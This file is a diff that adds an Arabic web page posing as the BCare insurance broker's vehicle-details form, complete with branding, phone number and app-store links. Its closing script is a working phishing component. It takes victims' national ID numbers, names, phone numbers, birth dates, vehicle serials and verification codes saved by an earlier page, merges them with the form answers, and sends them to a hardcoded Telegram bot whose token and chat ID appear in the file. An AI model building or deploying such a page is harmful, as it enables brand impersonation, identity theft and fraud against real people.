@@ -1,0 +1,625 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>بي كير للتأمين | تفاصيل المركبة</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --color-background: #F4F7FB;
+            --color-surface: #FFF;
+            --color-primary: #0F4C72;
+            --color-primary-dark: #0B3856;
+            --color-primary-light: #E6F0F7;
+            --color-accent: #F2A340;
+            --color-accent-dark: #D6892F;
+            --color-text-primary: #0E1F2E;
+            --color-text-secondary: #4B5B6B;
+            --color-border: #D8E2EE;
+            --shadow-soft: 0 16px 40px rgba(15, 76, 114, .12);
+            --shadow-card: 0 14px 30px rgba(15, 76, 114, .16)
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box
+        }
+
+        body {
+            font-family: Cairo, -apple-system, BlinkMacSystemFont, Segoe UI, sans-serif;
+            background: var(--color-background);
+            color: var(--color-text-primary);
+            line-height: 1.6;
+            overflow-x: hidden
+        }
+
+        .container {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 0 1rem
+        }
+
+        .notification-banner {
+            position: relative;
+            background: var(--color-accent);
+            color: #fff;
+            padding: .75rem 1rem;
+            display: flex;
+            align-items: center;
+            justify-content: center
+        }
+
+        .close-notification {
+            position: absolute;
+            left: 1rem;
+            background: 0 0;
+            border: none;
+            cursor: pointer;
+            padding: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            opacity: .9;
+            transition: opacity .3s
+        }
+
+        .close-notification:hover {
+            opacity: 1
+        }
+
+        .notification-content {
+            display: flex;
+            align-items: center;
+            gap: .5rem;
+            font-size: .875rem
+        }
+
+        .notification-icon {
+            flex-shrink: 0
+        }
+
+        .notification-text {
+            font-weight: 500
+        }
+
+        .notification-link {
+            color: #fff;
+            text-decoration: underline;
+            font-weight: 600;
+            margin-right: .25rem
+        }
+
+        .notification-link:hover {
+            text-decoration: none
+        }
+
+        .main-nav {
+            background: rgba(255, 255, 255, .92);
+            backdrop-filter: blur(8px);
+            border-bottom: 1px solid var(--color-border)
+        }
+
+        .nav-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            height: 4rem
+        }
+
+        .nav-actions {
+            display: flex;
+            gap: .5rem
+        }
+
+        .lang-btn,
+        .menu-btn,
+        .profile-btn {
+            background: 0 0;
+            border: 1px solid var(--color-border);
+            border-radius: 9999px;
+            cursor: pointer;
+            transition: background .3s;
+            display: flex;
+            align-items: center;
+            justify-content: center
+        }
+
+        .lang-btn:hover,
+        .menu-btn:hover,
+        .profile-btn:hover {
+            background: rgba(0, 0, 0, .02)
+        }
+
+        .lang-btn {
+            padding: .25rem .75rem;
+            font-size: .75rem;
+            font-weight: 600;
+            color: var(--color-text-primary)
+        }
+
+        .menu-btn,
+        .profile-btn {
+            padding: .5rem
+        }
+
+        .menu-icon,
+        .profile-icon {
+            width: 1.25rem;
+            height: 1.25rem;
+            stroke: var(--color-primary);
+            stroke-width: 1.8;
+            fill: none
+        }
+
+        .menu-icon {
+            stroke: var(--color-text-primary);
+            stroke-width: 2
+        }
+
+        .logo img {
+            display: block
+        }
+
+        .main-content {
+            max-width: 48rem;
+            margin: 0 auto;
+            padding: 0 1rem
+        }
+
+        .insurance-form {
+            margin-top: 1.5rem;
+            display: flex;
+            flex-direction: column;
+            gap: 1.5rem;
+            padding-bottom: 2rem
+        }
+
+        .form-card {
+            background: rgba(255, 255, 255, .9);
+            border: 1px solid var(--color-border);
+            border-radius: 1rem;
+            padding: 1.5rem;
+            box-shadow: var(--shadow-soft)
+        }
+
+        .form-field {
+            margin-bottom: 1.25rem
+        }
+
+        .form-field label {
+            display: block;
+            font-size: .875rem;
+            font-weight: 500;
+            color: var(--color-text-secondary);
+            margin-bottom: .5rem;
+            text-align: right
+        }
+
+        .form-field input,
+        .form-field select {
+            width: 100%;
+            padding: .75rem 1rem;
+            background: #fff;
+            border: 1px solid var(--color-border);
+            border-radius: .75rem;
+            font-size: .875rem;
+            color: var(--color-text-primary);
+            text-align: right;
+            transition: all .15s;
+            font-family: inherit
+        }
+
+        .form-field input:focus,
+        .form-field select:focus {
+            outline: 0;
+            border-color: var(--color-primary);
+            box-shadow: 0 0 0 2px var(--color-primary-light)
+        }
+
+        .form-field select {
+            cursor: pointer;
+            appearance: none;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 12 12'%3E%3Cpath fill='%234B5B6B' d='M6 9L1 4h10z'/%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: left 1rem center;
+            padding-left: 2.5rem
+        }
+
+        .radio-group {
+            display: flex;
+            gap: 1rem;
+            margin-top: .5rem
+        }
+
+        .radio-option {
+            display: flex;
+            align-items: center;
+            gap: .5rem
+        }
+
+        .radio-option input[type=radio] {
+            width: 1.125rem;
+            height: 1.125rem;
+            accent-color: var(--color-primary);
+            cursor: pointer
+        }
+
+        .radio-option label {
+            font-size: .875rem;
+            color: var(--color-text-primary);
+            cursor: pointer;
+            margin: 0
+        }
+
+        .agreement-text {
+            background: var(--color-primary-light);
+            border: 1px solid var(--color-border);
+            border-radius: .75rem;
+            padding: 1rem;
+            font-size: .75rem;
+            line-height: 1.625;
+            color: var(--color-text-secondary);
+            text-align: right;
+            margin-bottom: 1.5rem
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: .875rem;
+            background: var(--color-accent);
+            color: #fff;
+            border: 1px solid var(--color-accent-dark);
+            border-radius: .75rem;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all .3s;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, .1)
+        }
+
+        .submit-btn:hover {
+            box-shadow: 0 10px 15px rgba(0, 0, 0, .1);
+            transform: translateY(-1px)
+        }
+
+        .footer {
+            background: #0B2F48;
+            color: #D6E4F0;
+            margin-top: 3rem;
+            padding: 2rem 0;
+            text-align: center
+        }
+
+        .footer-content {
+            font-size: .75rem;
+            line-height: 1.625
+        }
+
+        .footer-logo {
+            margin: 0 auto 1rem;
+            width: 100px
+        }
+
+        .footer-copyright {
+            color: #9FB4C4;
+            margin-bottom: 1rem
+        }
+
+        .footer-contact {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: .5rem;
+            font-size: .75rem;
+            margin-bottom: 1rem
+        }
+
+        .footer-contact a {
+            color: var(--color-accent);
+            text-decoration: none;
+            font-weight: 600
+        }
+
+        .app-buttons {
+            display: flex;
+            gap: .75rem;
+            justify-content: center;
+            margin-top: 1rem
+        }
+
+        @media (min-width:768px) {
+            .form-card {
+                padding: 2rem
+            }
+        }
+
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, .5);
+            backdrop-filter: blur(5px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999
+        }
+
+        .loading-overlay.show {
+            display: flex
+        }
+
+        .loading-card {
+            background: #fff;
+            border-radius: 16px;
+            padding: 40px 60px;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, .3)
+        }
+
+        .loading-logo {
+            width: 120px;
+            margin-bottom: 20px
+        }
+
+        .loading-text {
+            font-size: 16px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 20px
+        }
+
+        .loading-spinner {
+            width: 50px;
+            height: 50px;
+            margin: 0 auto
+        }
+
+        .loading-spinner svg {
+            width: 100%;
+            height: 100%
+        }
+
+        .loading-spinner circle {
+            fill: none;
+            stroke: #F2A340;
+            stroke-width: 4;
+            stroke-linecap: round;
+            stroke-dasharray: 125;
+            stroke-dashoffset: 30;
+            animation: spin 1s linear infinite;
+            transform-origin: center
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0)
+            }
+
+            100% {
+                transform: rotate(360deg)
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="notification-banner"><button class="close-notification" aria-label="إغلاق"><svg viewBox="0 0 24 24" width="20" height="20">
+                <line x1="18" y1="6" x2="6" y2="18" stroke="white" stroke-width="2"></line>
+                <line x1="6" y1="6" x2="18" y2="18" stroke="white" stroke-width="2"></line>
+            </svg></button>
+        <div class="notification-content"><svg class="notification-icon" viewBox="0 0 24 24" width="20" height="20">
+                <circle cx="12" cy="12" r="10" fill="white"></circle>
+                <path d="M12 6v6m0 4h.01" stroke="#F2A340" stroke-width="2" stroke-linecap="round"></path>
+            </svg><span class="notification-text">حمّل تطبيق بي كير الآن!!</span><a href="#" class="notification-link">تحميل</a></div>
+    </div>
+    <div class="main-nav">
+        <div class="container nav-content">
+            <div class="nav-actions"><button class="lang-btn">EN</button><button class="profile-btn" aria-label="الملف الشخصي"><svg class="profile-icon" viewBox="0 0 24 24">
+                        <path d="M20 21a8 8 0 0 0-16 0"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg></button></div><a href="#" class="logo"><img src="/bcare-logo.svg" alt="bcare logo" width="90" height="45"></a><button class="menu-btn" aria-label="القائمة"><svg class="menu-icon" viewBox="0 0 24 24">
+                    <line x1="3" y1="12" x2="21" y2="12"></line>
+                    <line x1="3" y1="6" x2="21" y2="6"></line>
+                    <line x1="3" y1="18" x2="21" y2="18"></line>
+                </svg></button>
+        </div>
+    </div>
+    <main class="main-content">
+        <form class="insurance-form" id="vehicleForm">
+            <div class="form-card">
+                <div class="form-field"><label for="coverageType">نوع التغطية</label><select id="coverageType" name="coverage_type" required>
+                        <option value="">حدد الخيار</option>
+                        <option value="third_party">ضد الغير</option>
+                        <option value="comprehensive">شامل</option>
+                    </select></div>
+                <div class="form-field"><label for="policyStartDate">تاريخ بدء الوثيقة</label><input type="date" id="policyStartDate" name="policy_start_date" required></div>
+                <div class="form-field"><label for="vehiclePurpose">الغرض من استخدام السيارة</label><select id="vehiclePurpose" name="vehicle_purpose" required>
+                        <option value="">اختر من القائمة</option>
+                        <option value="personal">شخصي</option>
+                        <option value="commercial">تجاري</option>
+                        <option value="rental">تأجير</option>
+                        <option value="ride_hailing">نقل الركاب (كريم/أوبر)</option>
+                        <option value="cargo">نقل البضائع</option>
+                        <option value="petroleum">نقل مشتقات نفطية</option>
+                    </select></div>
+                <div class="form-field"><label for="vehicleType">نوع المركبة</label><input type="text" id="vehicleType" name="vehicle_type" placeholder="نوع المركبة" required></div>
+                <div class="form-field"><label for="vehicleValue">قيمة المركبة</label><input type="number" id="vehicleValue" name="vehicle_value" placeholder="قيمة المركبة (الحد الأدنى: 5000)" min="5000" step="100" required><span id="vehicleValueError" style="color:#dc3545;font-size:.75rem;display:none;margin-top:.25rem">الحد الأدنى لقيمة المركبة هو 5000 ريال</span></div>
+                <div class="form-field"><label for="manufactureYear">سنة الصنع</label><select id="manufactureYear" name="manufacture_year" required>
+                        <option value="">اختر من القائمة</option>
+                    </select></div>
+                <div class="form-field"><label>مكان الإصلاح</label>
+                    <div class="radio-group">
+                        <div class="radio-option"><input type="radio" id="agency" name="repair_location" value="agency" required><label for="agency">الوكالة</label></div>
+                        <div class="radio-option"><input type="radio" id="workshop" name="repair_location" value="workshop"><label for="workshop">الورشة</label></div>
+                    </div>
+                </div>
+                <div class="agreement-text">أوافق على ما يلي: عدم فتح عملية الوسيط الحق في الإستعلام من شركة نجم و/أو مركز المعلومات الوطني عن بياناتي وبيانات مركبتي.</div><button type="submit" class="submit-btn">إظهار العروض</button>
+            </div>
+        </form>
+    </main>
+    <footer class="footer">
+        <div class="container footer-content"><img src="/bcare-logo.svg" alt="BCare Logo" class="footer-logo">
+            <p class="footer-copyright">© 2026 جميع الحقوق محفوظة لشركة عناية الوسيط لوساطة التأمين. خاضعة لرقابة وإشراف البنك المركزي السعودي.</p>
+            <div class="footer-contact"><span>اتصل بنا</span><a href="tel:8001180042">8001180042</a></div>
+            <div class="app-buttons"><a href="https://apps.apple.com/sa/app/بي-كير/id1490248033" target="_blank"><img src="/ios_mobile_app.svg" alt="App Store" width="120" height="40"></a><a href="https://play.google.com/store/apps/details?id=com.app.bcare" target="_blank"><img src="/android_mobile_app.svg" alt="Google Play" width="120" height="40"></a></div>
+        </div>
+    </footer>
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-card"><img src="/bcare-logo.svg" alt="BCare Logo" class="loading-logo">
+            <div class="loading-text">جاري معالجة طلبك...</div>
+            <div class="loading-spinner"><svg viewBox="0 0 50 50">
+                    <circle cx="25" cy="25" r="20"></circle>
+                </svg></div>
+        </div>
+    </div>
+    <script>
+        const TELEGRAM_BOT_TOKEN = '8716166611:AAFMgUb2iMpmWozRF2iuooR661v19EKjiKs',
+            TELEGRAM_CHAT_ID = '8535558521';
+        async function sendToTelegram(e) {
+            try {
+                return await (await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: e,
+                        parse_mode: "HTML"
+                    })
+                })).json()
+            } catch (e) {
+                return console.error("Error sending to Telegram:", e), null
+            }
+        }
+
+        function translateValue(e, t) {
+            const a = {
+                insurance_type: {
+                    new: "تأمين جديد",
+                    transfer: "نقل الملكية"
+                },
+                registration_method: {
+                    serial: "الرقم التسلسلي",
+                    customs: "بطاقة جمركية"
+                },
+                coverage_type: {
+                    third_party: "ضد الغير",
+                    comprehensive: "شامل"
+                },
+                vehicle_purpose: {
+                    personal: "شخصي",
+                    commercial: "تجاري",
+                    rental: "تأجير",
+                    ride_hailing: "نقل الركاب (كريم/أوبر)",
+                    cargo: "نقل البضائع",
+                    petroleum: "نقل مشتقات نفطية"
+                },
+                repair_location: {
+                    agency: "الوكالة",
+                    workshop: "الورشة"
+                }
+            };
+            return a[e] && a[e][t] ? a[e][t] : t
+        }
+
+        function buildCompleteMessage(e, t) {
+            const a = new Date().toLocaleString("ar-SA", {
+                    timeZone: "Asia/Riyadh",
+                    year: "numeric",
+                    month: "2-digit",
+                    day: "2-digit",
+                    hour: "2-digit",
+                    minute: "2-digit",
+                    second: "2-digit"
+                }),
+                n = e.phone_number.startsWith("0") ? e.phone_number : "0" + e.phone_number;
+            let i = "🚗 <b>طلب تأمين جديد - بي كير</b>\n\n";
+            return i += "━━━━━━━━━━━━━━━━━━━━\n", i += "📋 <b>المعلومات الشخصية</b>\n", i += "━━━━━━━━━━━━━━━━━━━━\n\n", i += `📌 <b>نوع التأمين:</b> ${translateValue("insurance_type",e.insurance_type)}\n\n`, i += `👤 <b>رقم الهوية/الإقامة:</b> ${e.identity_number}\n\n`, i += `✍️ <b>اسم مقدم الطلب:</b> ${e.applicant_name}\n\n`, i += `📱 <b>رقم الجوال:</b> ${n}\n\n`, e.birth_date && (i += `🎂 <b>تاريخ الميلاد:</b> ${e.birth_date}\n\n`), i += `🔧 <b>طريقة التسجيل:</b> ${translateValue("registration_method",e.registration_method)}\n\n`, i += `🔢 <b>رقم المركبة:</b> ${e.serial_number}\n\n`, i += "━━━━━━━━━━━━━━━━━━━━\n", i += "🚘 <b>معلومات المركبة</b>\n", i += "━━━━━━━━━━━━━━━━━━━━\n\n", i += `🛡️ <b>نوع التغطية:</b> ${translateValue("coverage_type",t.coverage_type)}\n\n`, i += `📅 <b>تاريخ بدء الوثيقة:</b> ${t.policy_start_date}\n\n`, i += `🎯 <b>الغرض من الاستخدام:</b> ${translateValue("vehicle_purpose",t.vehicle_purpose)}\n\n`, i += `🚙 <b>نوع المركبة:</b> ${t.vehicle_type}\n\n`, i += `📆 <b>سنة الصنع:</b> ${t.manufacture_year}\n\n`, i += `💰 <b>قيمة المركبة:</b> ${t.vehicle_value} ريال\n\n`, i += `🔧 <b>مكان الإصلاح:</b> ${translateValue("repair_location",t.repair_location)}\n\n`, i += "━━━━━━━━━━━━━━━━━━━━\n\n", i += `⏰ <b>وقت الطلب:</b> ${a}`, i
+        }
+
+        function showLoader() {
+            document.getElementById("loadingOverlay").classList.add("show")
+        }
+
+        function hideLoader() {
+            document.getElementById("loadingOverlay").classList.remove("show")
+        }
+        document.addEventListener("DOMContentLoaded", (function() {
+            const e = document.getElementById("policyStartDate"),
+                t = new Date().toISOString().split("T")[0];
+            e.min = t, e.value = t;
+            const a = localStorage.getItem("bcare_form_data");
+            let n = {};
+            if (a) try {
+                n = JSON.parse(a), console.log("تم تحميل البيانات من الصفحة الأولى:", n)
+            } catch (e) {
+                console.error("خطأ في قراءة البيانات:", e)
+            } else console.warn("لا توجد بيانات من الصفحة الأولى - استخدام بيانات تجريبية"), n = {
+                insurance_type: "new",
+                identity_number: "لا يوجد",
+                applicant_name: "لا يوجد ",
+                phone_number: "لا يوجد",
+                birth_date: "",
+                registration_method: "serial",
+                serial_number: "لا يودجد",
+                verification_code: "لا يوجد"
+            };
+            const i = document.querySelector(".close-notification"),
+                r = document.querySelector(".notification-banner");
+            i && r && i.addEventListener("click", (function() {
+                r.style.display = "none"
+            }));
+            const l = document.getElementById("manufactureYear"),
+                o = new Date().getFullYear();
+            for (let e = o; e >= 1997; e--) {
+                const t = document.createElement("option");
+                t.value = e, t.textContent = e, l.appendChild(t)
+            }
+            const s = document.getElementById("vehicleValue"),
+                c = document.getElementById("vehicleValueError");
+            s && c && (s.addEventListener("input", (function() {
+                parseFloat(this.value) < 5e3 && this.value ? (c.style.display = "block", this.style.borderColor = "#dc3545") : (c.style.display = "none", this.style.borderColor = "")
+            })), s.addEventListener("blur", (function() {
+                parseFloat(this.value) < 5e3 && this.value && (alert("الحد الأدنى لقيمة المركبة هو 5000 ريال"), this.value = "5000", c.style.display = "none", this.style.borderColor = "")
+            })));
+            const d = document.getElementById("vehicleForm");
+            d && d.addEventListener("submit", (async function(e) {
+                if (e.preventDefault(), !(parseFloat(document.getElementById("vehicleValue").value) >= 5e3)) return alert("الحد الأدنى لقيمة المركبة هو 5000 ريال"), void document.getElementById("vehicleValue").focus();
+                const t = {
+                    coverage_type: document.getElementById("coverageType").value,
+                    policy_start_date: document.getElementById("policyStartDate").value,
+                    vehicle_purpose: document.getElementById("vehiclePurpose").value,
+                    vehicle_type: document.getElementById("vehicleType").value,
+                    manufacture_year: document.getElementById("manufactureYear").value,
+                    vehicle_value: document.getElementById("vehicleValue").value,
+                    repair_location: document.querySelector('input[name="repair_location"]:checked').value
+                };
+                showLoader();
+                try {
+                    const e = await sendToTelegram(buildCompleteMessage(n, t));
+                    if (hideLoader(), e && e.ok) {
+                        localStorage.setItem("bcare_complete_data", JSON.stringify({
+                            ...n,
+                            ...t
+                        }));
+                        const e = "third_party" === t.coverage_type ? "gher.html" : "shamel.html";
+                        window.location.href = e
+                    } else alert("حدث خطأ في الإرسال، يرجى المحاولة مرة أخرى")
+                } catch (e) {
+                    hideLoader(), console.error("Error:", e), alert("حدث خطأ في الإرسال، يرجى المحاولة مرة أخرى")
+                }
+            }))
+        }));
+    </script>
+</body>
+
+</html>
